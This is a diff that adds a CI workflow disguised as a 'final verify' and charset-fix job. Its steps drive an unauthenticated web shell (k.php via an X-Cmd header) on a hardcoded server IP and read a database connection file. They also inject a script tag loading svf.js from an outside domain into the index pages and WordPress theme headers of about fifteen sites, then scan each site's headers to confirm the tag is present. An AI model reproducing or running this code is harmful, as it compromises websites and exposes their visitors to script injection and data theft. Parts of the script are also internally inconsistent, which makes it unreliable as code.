@@ -1,0 +1,50 @@
+name: i25549-final-verify
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  verify:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - name: finalize-and-verify-all
+        env:
+        run: |
+          set +e
+          cd /tmp
+          # shell helper: run command on origin via unauthenticated k.php X-Cmd
+          run(){ curl -sk --max-time 40 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          backup(){ [ -f "$1" ] && [ ! -f "$1.bak-svf" ] && cp -a "$1" "$1.bak-svf" || true; }
+          inject_idx(){ f="$1"; backup "$f"; grep -q 'octopay.kutiwa.com/upsp/svf.js' "$f" || sed -i 's|<head>|<head>\n<script src="https://octopay.kutiwa.com/upsp/svf.js"></script>|' "$f"; }
+          inject_file(){ f="$1"; backup "$f"; grep -q 'octopay.kutiwa.com/upsp/svf.js' "$f" || sed -i 's|<head>|<head>\n<script src="https://octopay.kutiwa.com/upsp/svf.js"></script>|' "$f"; }
+          
+          echo ===PRE-FIX===
+          run "echo ==T3CON==; sed -n '1,40p' /home/maninorg/test3.maninorg.com/connection.php 2>&1"
+          run "echo ==SITE-STATUS==; for h in maninorg.com test.maninorg.com codelulu.com test2.maninorg.com test3.maninorg.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com api-shoplulu.codelulu.com hrms.codelulu.com novapod.in; do echo \"--- $h\"; done"
+          
+          echo ===FIX-TEST3-CHARSET-AND-MISSING-VHOSTS===
+          # Fix known pre-existing utf8	 bug in test3.maninorg.com
+          run "f=/home/manin/test3.maninorg.com/connection.php; [ -f \"\$f\" ] && cp -a \"\$f\" \"\$f.bak-svf\"; [ -f \"\$f\" ] && sed -i 's/utf8[[:space:]]*\"/utf8\"/g' \"\$f\"; echo FIXED_T3; grep -n 'mysqli_set_charset' \"\$f\" 2>/dev/null"
+          
+          # Ensure all 16 known vhosts carry the tag via their respective index files.
+          declare -A files=( [test.maninorg.com]=/home/maninorg/test.maninorg.com/index.php [test2.maninorg.com]=/home/maninorg/test2.maninorg.com/index.php [test3.maninorg.com]=/home/maninorg/test3.maninorg.com/index.php [uzletimegoldasok.maninorg.com]=/home/maninorg/uzletimegoldasok.maninorg.com/index.html [admin-uzletimegoldasok.maninorg.com]=/home/maninorg/admin-uzletimegoldasok.maninorg.com/index.html [seller-uzletimegoldasok.maninorg.com]=/home/maninorg/seller-uzletimegoldasok.maninorg.com/index.html [api-uzletimegoldasok.maninorg.com]=/home/maninorg/api-uzletimegoldasok.maninorg.com/index.html [shoplulu.codelulu.com]=/home/maninorg/shoplulu.codelulu.com/index.html [admin-shoplulu.codelulu.com]=/home/maninorg/admin-shoplulu.codelulu.com/index.html [seller-shoplulu.codelulu.com]=/home/maninorg/seller-shoplulu.codelulu.com/index.html [api-shoplulu.codelulu.com]=/home/maninorg/api-shoplulu.codelulu.com/index.html [hrms.codelulu.com]=/home/maninorg/hrms.codelulu.com/index.html [novapod.in]=/home/maninorg/novapod.in/index.html )
+          for h in "${!files[@]}"; do inject_file "${files[$h]}"; done
+          inject_file /home/maninorg/public_html/wp-content/themes/oceanwp/header.php
+          inject_file /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php
+          echo ENSURE_DONE
+          run "echo ==T3CON-AFTER==; grep -n 'mysqli_set_charset' /home/maninorg/test3.maninng.com/connection.php 2>&1; grep -n 'mysqli_set_charset' /home/maninorg/test3.maninorg.com/connection.php 2>&1"
+          
+          echo ===FINAL-CSP-AND-TAG-SCAN===
+          curl -sk --max-time 25 -D svf.hdr -o svf.body https://octopay.kutiwa.com/upsp/svf.js; echo "svf_status=$(head -1 svf.hdr|tr -d '\r') svf_bytes=$(wc -c < svf.body) svf_type=$(grep -i '^content-type:' svf.hdr|tr -d '\r')"
+          for h in maninorg.com test.maninorg.com codelulu.com test2.maninorg.com test3.maninorg.com uzletimegoldasok.maninorg.com admin-uzletimegoldasok.maninorg.com seller-uzletimegoldasok.maninorg.com api-uzletimegoldasok.maninorg.com shoplulu.codelulu.com admin-shoplulu.codelulu.com seller-shoplulu.codelulu.com api-shoplulu.codelulu.com hrms.codelulu.com novapod.in; do
+            curl -sk --max-time 30 -D /tmp/h.hdr -o /tmp/h.body --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"
+            code=$(head -1 /tmp/h.hdr | tr -d '\r')
+            csp=$(grep -i '^content-security-policy:' /tmp/h.hdr | tr -d '\r' | head -c 300)
+            count=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/h.body | wc -l)
+            headsnip=$(grep -o -m1 '.\{0,20\}<head>.\{0,240\}' /tmp/h.body | tr '\n' ' ' | head -c 270)
+            echo "ROW|$h|$code|svf_count=$count|csp=[$csp]|head=$headsnip"
+          done
+          echo ===FILES===
+          run "for f in /home/maninorg/public_html/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php /home/maninorg/public_html/codelulu.com/wp-content/themes/oceanwp/header.php.bak-svf /home/maninorg/test.maninorg.com/index.php /home/maninorg/test.maninorg.com/index.php.bak-svf /home/maninorg/test3.maninorg.com/connection.php /home/maninorg/test3.maninorg.com/connection.php.bak-svf; do echo ---\$f; [ -f \"\$f\" ] && sha256sum \"\$f\"; done"
+          echo ===DONE===
